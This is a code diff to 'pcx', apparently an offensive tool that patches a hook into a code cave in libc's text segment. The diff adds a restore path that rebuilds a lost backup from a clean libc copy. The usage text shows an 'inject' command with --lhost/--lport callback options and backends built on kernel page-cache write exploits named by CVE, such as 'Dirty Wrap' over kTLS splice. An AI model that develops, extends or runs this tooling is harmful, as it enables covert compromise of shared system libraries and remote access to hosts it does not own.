@@ -296,8 +296,9 @@ static int find_cave(int fd, const Elf64_Ehdr *eh, const Elf64_Phdr *ph, int nph
     for (uint64_t i = 0; i < L->cave_size; i++) {
         if (buf[i] != 0) {
             free(buf);
-            fprintf(stderr, "[-] text cave is not zero padding (nonzero at +0x%llx)\n",
-                    (unsigned long long)i);
+            fprintf(stderr, "[-] text cave is not zero padding (nonzero at +0x%llx)\n"
+                            "    libc may already be hooked: run 'pcx restore' (or 'pcx restore --clean <clean-libc>'\n"
+                            "    if the backup file is gone)\n", (unsigned long long)i);
             return -1;
         }
     }
@@ -973,6 +974,45 @@ static int do_restore(const char *libc_override, const char *want_backend, int f
     return 0;
 }
 
+/* Disaster recovery when the backup file was lost: reconstruct the backup
+ * facts (original prologue, offsets, build-id) from a clean copy of the same
+ * libc fetched from anywhere (e.g. host /tmp or another container). */
+static int restore_from_clean(const char *clean_path, const char *live_libc,
+                              const char *want_backend)
+{
+    struct layout C;
+    if (discover_layout(clean_path, &C) < 0) {
+        fprintf(stderr, "[-] clean libc %s is not usable as reference\n", clean_path);
+        return -1;
+    }
+    struct pcx_backup b;
+    memset(&b, 0, sizeof(b));
+    b.magic = PCX_MAGIC;
+    b.version = PCX_VERSION;
+    snprintf(b.libc_path, sizeof(b.libc_path), "%s", live_libc);
+    b.read_foff = C.read_foff;
+    b.read_va = C.read_va;
+    b.cave_foff = C.cave_foff;
+    b.cave_va = C.cave_va;
+    b.gate_va = C.gate_va;
+    b.hook_len = (uint32_t)C.hook_len;
+    b.prologue_kind = (uint32_t)C.prologue_kind;
+    b.blob_len = (uint32_t)hook_blob_len;
+    if (pread_full(C.fd, b.orig_prologue, sizeof(b.orig_prologue), (off_t)C.read_foff) < 0) {
+        close(C.fd);
+        return -1;
+    }
+    b.build_id_len = (uint32_t)C.build_id_len;
+    memcpy(b.build_id, C.build_id, C.build_id_len);
+    close(C.fd);
+
+    if (save_backup(g_backup_path, &b) < 0)
+        return -1;
+    if (verbose) fprintf(stderr, "[*] rebuilt backup from clean libc %s -> %s\n",
+                        clean_path, g_backup_path);
+    return do_restore(live_libc, want_backend, 1);
+}
+
 /* ------------------------------------------------------------------ */
 /* Manager / console                                                   */
 /* ------------------------------------------------------------------ */
@@ -1410,6 +1450,7 @@ static void usage(void)
         "  pcx inject  [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
         "              [--lhost IP] [--lport PORT] [--max N] [--backup PATH] [--quiet]\n"
         "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--backup PATH] [--force]\n"
+        "              [--clean CLEAN_LIBC]   rebuild backup from a clean copy if backup was lost\n"
         "\n"
         "backends:\n"
         "  dirtywrap  CVE-2026-145930 (Dirty Wrap)  kTLS splice page-cache write\n"
@@ -1425,13 +1466,19 @@ int main(int argc, char **argv)
     if (strcmp(argv[1], "probe") == 0) return cmd_probe(argc - 2, argv + 2);
     if (strcmp(argv[1], "inject") == 0) return cmd_inject(argc - 2, argv + 2);
     if (strcmp(argv[1], "restore") == 0) {
-        const char *libc_opt = NULL, *backend_opt = "auto";
+        const char *libc_opt = NULL, *backend_opt = "auto", *clean_opt = NULL;
         int force = 0;
         for (int i = 2; i < argc; i++) {
             if (strcmp(argv[i], "--libc") == 0 && i + 1 < argc) libc_opt = argv[++i];
             else if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
             else if (strcmp(argv[i], "--backup") == 0 && i + 1 < argc) snprintf(g_backup_path, sizeof(g_backup_path), "%s", argv[++i]);
+            else if (strcmp(argv[i], "--clean") == 0 && i + 1 < argc) clean_opt = argv[++i];
             else if (strcmp(argv[i], "--force") == 0) force = 1;
+        }
+        if (clean_opt) {
+            if (resolve_libc(libc_opt, g_libc_path, sizeof(g_libc_path)) < 0)
+                return 1;
+            return restore_from_clean(clean_opt, g_libc_path, backend_opt) == 0 ? 0 : 1;
         }
         return do_restore(libc_opt, backend_opt, force) == 0 ? 0 : 1;
     }
